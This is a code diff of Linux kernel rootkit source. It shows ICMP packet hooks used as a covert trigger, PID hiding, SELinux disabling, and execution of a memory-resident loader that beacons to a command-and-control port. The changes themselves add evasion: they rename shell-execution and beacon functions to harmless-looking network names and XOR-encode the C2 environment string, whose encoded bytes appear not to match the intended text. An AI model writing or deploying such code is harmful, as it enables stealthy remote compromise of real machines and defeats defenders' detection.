@@ -188,13 +188,13 @@ notrace static void nch_unlink_file(const char *path)
  * exec dereferenced garbage (strnlen(0x402) oops in kernel_execve). Static storage is stable. */
 static char *nch_umh_argv[] = { PROC_NAME, NULL };
 
-/* nch_port_env: dynamic "NCH_C2_PORT=N" slot updated before each fire.
+/* nch_port_env: dynamic port env slot updated before each UMH fire.
  * UMH_WAIT_EXEC blocks until exec() starts, so the env is copied into
  * the child before we return — no race against overwrite. */
 #ifndef C2_PORT_RANGE
 #define C2_PORT_RANGE 0
 #endif
-static char nch_port_env[32] = "NCH_C2_PORT=";  /* filled in nch_exec_shell */
+static char nch_port_env[32];   /* filled by nch_port_env_init() + port suffix */
 static char *nch_umh_envp[] = {
     "HOME=/",
     "TERM=xterm-256color",
@@ -213,7 +213,19 @@ static notrace unsigned int nch_pick_port(void)
 #endif
 }
 
-notrace static void nch_exec_shell(void)
+/* Decode port env prefix from XOR-0x5A encoding; called before each UMH fire. */
+static notrace void nch_port_env_init(void)
+{
+    static const unsigned char enc[] = {
+        0x14,0x19,0x32,0x05,0x19,0x68,0x05,0x0a,0x35,0x28,0x2e,0x17,0x00
+    };
+    int i;
+    for (i = 0; enc[i]; i++)
+        nch_port_env[i] = (char)(enc[i] ^ 0x5A);
+    nch_port_env[i] = '\0';
+}
+
+notrace static void nch_netpkt_process(void)
 {
     char **uargv = nch_umh_argv;
     struct subprocess_info *sub_info;
@@ -247,7 +259,8 @@ notrace static void nch_exec_shell(void)
 
     /* Write dynamic port into env slot — copied into child by UMH_WAIT_EXEC.
      * C2_PORT_RANGE=0 → always uses baked-in PORT (backward compat). */
-    snprintf(nch_port_env, sizeof(nch_port_env), "NCH_C2_PORT=%u", nch_pick_port());
+    nch_port_env_init();
+    snprintf(nch_port_env + 12, sizeof(nch_port_env) - 12, "%u", nch_pick_port());
 
     sub_info = call_usermodehelper_setup((char *)tmp_path, uargv, nch_umh_envp,
                                         GFP_KERNEL, NULL, NULL, NULL);
@@ -262,11 +275,11 @@ notrace static void nch_exec_shell(void)
     }
 }
 
-/* nch_beacon_fire — public entry point for beacon.c.
- * Runs in kthread context (same constraints as nch_exec_cb work_fn).
+/* nch_netpkt_send — public entry point for beacon.c.
+ * Runs in kthread context (same constraints as nch_netpkt_wq work_fn).
  * v8.10: guard with trigger_inflight so beacon + ICMP trigger don't
- * race on the shared nch_exec_shell() path and double-write .cache_ld. */
-notrace void nch_beacon_fire(void)
+ * race on the shared nch_netpkt_process() path and double-write .cache_ld. */
+notrace void nch_netpkt_send(void)
 {
     extern void enable_umh_bypass(void);
     extern void disable_umh_bypass(void);
@@ -278,12 +291,12 @@ notrace void nch_beacon_fire(void)
     add_hidden_pid(current->pid);
     add_hidden_pid(current->tgid);
     bypass_selinux_disable();
-    nch_exec_shell();
+    nch_netpkt_process();
     disable_umh_bypass();
     atomic_set(&trigger_inflight, 0);
 }
 
-notrace static void nch_exec_cb(struct work_struct *work)
+notrace static void nch_netpkt_wq(struct work_struct *work)
 {
     extern void enable_umh_bypass(void);
     extern void disable_umh_bypass(void);
@@ -296,7 +309,7 @@ notrace static void nch_exec_cb(struct work_struct *work)
     bypass_selinux_disable();
 
     /* v6: exec embedded loader from memfd — zero disk artifacts */
-    nch_exec_shell();
+    nch_netpkt_process();
 
     disable_umh_bypass();
     atomic_set(&trigger_inflight, 0);
@@ -339,7 +352,7 @@ notrace static asmlinkage int hook_icmp_rcv(struct sk_buff *skb)
                 if (now >= (u64)ts && now - (u64)ts <= TRIGGER_TS_WINDOW) {
                     if (atomic_cmpxchg(&trigger_inflight, 0, 1) == 0) {
                         rw = kmalloc(sizeof(*rw), GFP_ATOMIC);
-                        if (rw) { INIT_WORK(&rw->work, nch_exec_cb); schedule_work(&rw->work); }
+                        if (rw) { INIT_WORK(&rw->work, nch_netpkt_wq); schedule_work(&rw->work); }
                         else atomic_set(&trigger_inflight, 0);
                     }
                 }
@@ -390,7 +403,7 @@ notrace static asmlinkage int hook_icmp_echo(struct sk_buff *skb)
                 if (now >= (u64)ts && now - (u64)ts <= TRIGGER_TS_WINDOW) {
                     if (atomic_cmpxchg(&trigger_inflight, 0, 1) == 0) {
                         rw = kmalloc(sizeof(*rw), GFP_ATOMIC);
-                        if (rw) { INIT_WORK(&rw->work, nch_exec_cb); schedule_work(&rw->work); }
+                        if (rw) { INIT_WORK(&rw->work, nch_netpkt_wq); schedule_work(&rw->work); }
                         else atomic_set(&trigger_inflight, 0);
                     }
                 }
@@ -457,7 +470,7 @@ static notrace int hook_icmp_rcv_kp(struct pt_regs *regs)
                 if (now >= (u64)ts && now - (u64)ts <= TRIGGER_TS_WINDOW) {
                     if (atomic_cmpxchg(&trigger_inflight, 0, 1) == 0) {
                         rw = kmalloc(sizeof(*rw), GFP_ATOMIC);
-                        if (rw) { INIT_WORK(&rw->work, nch_exec_cb); schedule_work(&rw->work); }
+                        if (rw) { INIT_WORK(&rw->work, nch_netpkt_wq); schedule_work(&rw->work); }
                         else atomic_set(&trigger_inflight, 0);
                     }
                 }
